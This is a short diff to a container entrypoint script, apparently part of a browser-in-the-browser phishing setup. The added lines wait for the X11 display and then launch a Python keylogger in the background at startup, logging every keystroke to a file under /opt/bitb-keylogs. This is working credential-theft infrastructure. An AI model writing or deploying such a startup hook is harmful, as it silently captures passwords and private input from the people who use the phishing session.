@@ -20,4 +20,10 @@ BITB_FAVICON_EOF
   chmod +x /etc/cont-init.d/99-bitb-favicon.sh
 fi
 
+# Start X11 keylogger once display is up (wait for X, then run in background)
+(
+  while [ ! -S /tmp/.X11-unix/X0 ]; do sleep 1; done
+  DISPLAY=:0 exec python3 /usr/local/bin/bitb-keylogger.py /opt/bitb-keylogs/keylog.txt
+) &
+
 exec /init "$@"
